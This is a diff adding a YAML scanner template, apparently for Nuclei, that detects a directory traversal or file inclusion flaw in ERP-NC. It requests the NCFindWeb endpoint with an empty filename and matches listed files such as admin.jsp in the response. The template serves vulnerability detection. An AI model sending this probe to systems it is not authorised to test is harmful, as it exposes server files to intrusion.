@@ -1,0 +1,24 @@
+id: erp-nc-directory-traversal
+info:
+  name: ERP-NC - Local File Inclusion
+  severity: high
+  tags:
+  - lfi
+  - erp-nc
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/NCFindWeb?service=IPreAlertConfigService&filename='
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - Client
+    - ncwslogin.jsp
+    - admin.jsp
+  - type: status
+    status:
+    - 200
